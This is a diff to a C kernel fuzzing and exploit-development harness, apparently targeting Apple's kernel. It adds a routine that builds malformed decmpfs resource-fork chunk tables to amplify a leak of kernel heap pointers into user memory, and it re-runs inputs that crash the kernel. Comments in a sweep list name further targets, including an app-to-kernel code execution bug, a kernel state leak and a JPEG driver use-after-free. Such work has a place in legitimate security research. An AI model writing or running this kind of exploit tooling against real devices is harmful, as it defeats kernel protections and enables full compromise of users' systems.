@@ -1682,6 +1682,142 @@ static void decmpfs_rsrc_fuzz4(void)
     sum_line("rsrcfz4: done att=%d - check OPEN OK + kptrs", n);
 }
 
+// ===== rsrcfz5: amplify the chunk512 decode-path leak =====
+// rsrcfz4 chunk512 produced the FIRST kptrs seen through the decode path
+// (0xfffffffdfd624d60 / 0xfffffffefd6c9828 / 0xfffffffefd6c8f90).
+// Hypothesis: oversized stored chunk makes the LZBITMAP decoder read
+// compressed input past the rsrc buffer -> adjacent kernel heap lands
+// in our mmap. Sweep chunk sizes around 512, isolate which chunk index
+// leaks, vary payload content, and re-run the SIGBUS pair (e5jump/e3e5)
+// for reproducibility.
+static void decmpfs_rsrc_fuzz5(void)
+{
+    printf("[i] rsrcfz5: chunk512-neighborhood leak amplification\n");
+    const int CH = 8;
+    const uint64_t USIZE = (uint64_t)CH * 65536;
+
+    #define RSRC5_BUILD(buf, CLENS, CLENBYTES) do { \
+        uint32_t t_ = (CH + 1) * 4; \
+        memcpy((buf), &t_, 4); \
+        size_t ro_ = t_; \
+        uint32_t e_ = t_; \
+        for (int i_ = 0; i_ < CH; i_++) { \
+            e_ += (uint32_t)(CLENS)[i_]; \
+            memcpy((buf) + 4 + 4 * i_, &e_, 4); \
+            memset((buf) + ro_, 0xCC, (CLENS)[i_]); \
+            (buf)[ro_ + (CLENS)[i_] - 1] = 'A'; \
+            ro_ += (CLENS)[i_]; \
+        } \
+        (CLENBYTES) = ro_; \
+    } while (0)
+
+    char tag[64];
+    int n = 0;
+
+    // A: uniform chunk-size sweep around 512
+    static const int sizes[] = {128, 256, 384, 512, 640, 768, 1024, 1536, 2048, 4096};
+    for (unsigned i = 0; i < sizeof(sizes)/sizeof(sizes[0]); i++) {
+        int cl[8]; for (int j = 0; j < CH; j++) cl[j] = sizes[i];
+        static uint8_t b[40000]; size_t l = 0;
+        RSRC5_BUILD(b, cl, l);
+        snprintf(tag, sizeof(tag), "cs%d", sizes[i]);
+        rsrcfz4_one(tag, 10, USIZE, b, l); n++;
+    }
+
+    // B: single oversized chunk at each index (isolate leaker)
+    for (int idx = 0; idx < CH; idx++) {
+        int cl[8] = {2,2,2,2,2,2,2,2}; cl[idx] = 512;
+        uint8_t b[8192]; size_t l = 0;
+        RSRC5_BUILD(b, cl, l);
+        snprintf(tag, sizeof(tag), "one512_%d", idx);
+        rsrcfz4_one(tag, 10, USIZE, b, l); n++;
+    }
+
+    // C: chunk512 x4 repeats - is the 3-kptr leak reproducible?
+    for (int r = 0; r < 4; r++) {
+        int cl[8] = {512,512,512,512,512,512,512,512};
+        static uint8_t b[8192]; size_t l = 0;
+        RSRC5_BUILD(b, cl, l);
+        snprintf(tag, sizeof(tag), "c512r%d", r);
+        rsrcfz4_one(tag, 10, USIZE, b, l); n++;
+    }
+
+    // D: payload content on chunk512 - does 0xCC filler vs zeros vs
+    // structured bytes change what the decoder over-reads?
+    {
+        int cl[8] = {512,512,512,512,512,512,512,512};
+        static uint8_t b[8192]; size_t l = 0;
+        RSRC5_BUILD(b, cl, l);
+        memset(b + 36, 0x00, l - 36);
+        snprintf(tag, sizeof(tag), "c512zero"); rsrcfz4_one(tag, 10, USIZE, b, l); n++;
+    }
+    {
+        int cl[8] = {512,512,512,512,512,512,512,512};
+        static uint8_t b[8192]; size_t l = 0;
+        RSRC5_BUILD(b, cl, l);
+        for (size_t i = 36; i < l; i++) b[i] = arc4random() & 0xff;
+        snprintf(tag, sizeof(tag), "c512rand"); rsrcfz4_one(tag, 10, USIZE, b, l); n++;
+    }
+    {
+        // ascending bytes - look for length-prefixed structure the
+        // decoder might follow OOB
+        int cl[8] = {512,512,512,512,512,512,512,512};
+        static uint8_t b[8192]; size_t l = 0;
+        RSRC5_BUILD(b, cl, l);
+        for (size_t i = 36; i < l; i++) b[i] = (uint8_t)(i & 0xff);
+        snprintf(tag, sizeof(tag), "c512seq"); rsrcfz4_one(tag, 10, USIZE, b, l); n++;
+    }
+
+    // E: fewer chunks x bigger usize-per-chunk is fixed at 64k, but try
+    // CH=4 (256KB) and CH=16 (1MB) with 512B chunks
+    {
+        const int CH4 = 4;
+        uint32_t t4 = (CH4 + 1) * 4;
+        uint8_t b[8192]; memset(b, 0, sizeof(b));
+        memcpy(b, &t4, 4);
+        size_t ro = t4; uint32_t e = t4;
+        int cl[4] = {512,512,512,512};
+        for (int i = 0; i < CH4; i++) {
+            e += cl[i];
+            memcpy(b + 4 + 4 * i, &e, 4);
+            memset(b + ro, 0xCC, cl[i]);
+            ro += cl[i];
+        }
+        snprintf(tag, sizeof(tag), "ch4c512");
+        rsrcfz4_one(tag, 10, (uint64_t)CH4 * 65536, b, ro); n++;
+    }
+    {
+        const int CH16 = 16;
+        uint32_t t16 = (CH16 + 1) * 4;
+        static uint8_t b[16384]; memset(b, 0, sizeof(b));
+        memcpy(b, &t16, 4);
+        size_t ro = t16; uint32_t e = t16;
+        for (int i = 0; i < CH16; i++) {
+            e += 512;
+            memcpy(b + 4 + 4 * i, &e, 4);
+            memset(b + ro, 0xCC, 512);
+            ro += 512;
+        }
+        snprintf(tag, sizeof(tag), "ch16c512");
+        rsrcfz4_one(tag, 10, (uint64_t)CH16 * 65536, b, ro); n++;
+    }
+
+    // F: SIGBUS pair re-run - confirm e5jump/e3e5 still crash under guard
+    {
+        uint8_t b[8192]; size_t l = 0;
+        int cl2[8] = {2,2,2,2,2,2,2,2};
+        RSRC5_BUILD(b, cl2, l);
+        uint32_t *e = (uint32_t *)(b + 4);
+        e[5] = e[4] + 0x1000;
+        snprintf(tag, sizeof(tag), "e5jump"); rsrcfz4_one(tag, 10, USIZE, b, l); n++;
+        e[3] = e[2]; e[5] = e[4] + 0x1000;
+        snprintf(tag, sizeof(tag), "e3e5"); rsrcfz4_one(tag, 10, USIZE, b, l); n++;
+    }
+
+    printf("[i] rsrcfz5: done att=%d\n", n);
+    sum_line("rsrcfz5: done att=%d - chunk512 leak amplification", n);
+}
+
 // ===== AppleKeyStore selector fuzz =====
 // census: all 8 types OPEN; sel0/sel1 return kr=0 on zeroed 128B struct.
 // Not gated - driver parses input. Fuzz struct sizes + scalar combos,
@@ -1856,9 +1992,10 @@ static void keystore_probe(void)
         SWEEP_PHASE(decmpfs_abyss);     // decmpfs bytes_read underflow -> uninit kernel pages
         SWEEP_PHASE(decmpfs_rsrc_fuzz3); // rsrcfz v3: abyss-baseline + single mutations
         SWEEP_PHASE(decmpfs_rsrc_fuzz4); // rsrcfz v4: decode-path fuzz on working baseline
+        SWEEP_PHASE(decmpfs_rsrc_fuzz5); // rsrcfz v5: amplify chunk512 decode leak
         SWEEP_PHASE(svc_selmap_fuzz);   // generic selmap over all OPEN services
-        SWEEP_PHASE(keystore_probe);    // AppleKeyStore sel0-3 struct/scalar fuzz
-        SWEEP_PHASE(ave_recon);         // 64747 AVEVideoEncoder - app to kernel code exec
+        // keystore_probe dropped - sel0/1 are ping selectors, dead end
+        // ave_recon dropped - VT clamps dims before kernel, 64747 unreachable via VT
         SWEEP_PHASE(iosurface_accel_recon); // 64760 IOSurfaceAccelerator kernel state leak
         SWEEP_PHASE(jpeg_uaf_probe);    // 43816 async+close UAF - BEFORE fuzz wedges queue
         SWEEP_PHASE(jpeg_fuzz43816);    // 43816 field/bufsize/jpegmut/churn fuzz
